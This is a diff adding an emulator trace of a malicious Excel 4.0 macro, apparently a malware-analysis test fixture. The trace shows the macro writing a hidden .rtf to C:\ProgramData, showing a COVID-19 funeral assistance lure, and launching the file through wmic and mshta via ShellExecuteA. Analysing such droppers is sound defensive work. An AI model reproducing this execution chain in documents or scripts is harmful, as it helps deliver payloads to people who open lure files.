@@ -1,0 +1,23 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Macro1!N1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Macro1!N1
+XLM:N13                                          , FullEvaluation    , "COVID-19 Funeral Assistance Helpline 844-684-6333"
+XLM:N23                                          , FullEvaluation    , "C:\ProgramData\NytepQBffKmKxWMvY.rtf"
+XLM:N34                                          , FullEvaluation    , "MnmtsFNRSXQ"
+XLM:N47                                          , FullEvaluation    , "open"
+XLM:N61                                          , FullEvaluation    , "wmic.exe"
+XLM:N73                                          , HostAction        , FOPEN("C:\ProgramData\NytepQBffKmKxWMvY.rtf",3)
+XLM:N86                                          , FullEvaluation    , "JJCCCJJ"
+XLM:N101                                         , FullEvaluation    , FOR.CELL(N34,Sheet1!CI155:CJ2760,FALSE)
+XLM:N112                                         , HostAction        , 	FWRITE("C:\ProgramData\NytepQBffKmKxWMvY.rtf","\n")
+XLM:N123                                         , FullEvaluation    , NEXT
+XLM:N101                                         , FullEvaluation    , FOR.CELL(N34,Sheet1!CI155:CJ2760,FALSE)
+XLM:N112                                         , HostAction        , 	FWRITE("C:\ProgramData\NytepQBffKmKxWMvY.rtf","\n")
+XLM:N138                                         , FullEvaluation    , 	"ShellExecuteA"
+XLM:N150                                         , HostAction        , 	ALERT("COVID-19 Funeral Assistance Helpline 844-684-6333")
+XLM:N163                                         , FullEvaluation    , 	"Shell32"
+XLM:N173                                         , HostAction        , 	FCLOSE("C:\ProgramData\NytepQBffKmKxWMvY.rtf")
+XLM:N187                                         , FullEvaluation    , 	"process call create ""mshta.exe C:\ProgramData\NytepQBffKmKxWMvY.rtf"""
+XLM:N202                                         , HostAction        , 	CALL("Shell32","ShellExecuteA","JJCCCJJ",0,"open","wmic.exe","process call create ""mshta.exe C:\ProgramData\NytepQBffKmKxWMvY.rtf""",0,5)
+WINRT                                            , CallDLL           , shell32.ShellExecuteA(0,"open","wmic.exe","process call create ""mshta.exe C:\ProgramData\NytepQBffKmKxWMvY.rtf""",0,5) -> 0 [PartialEvaluation]
+XLM:N212                                         , End               , 	HALT()
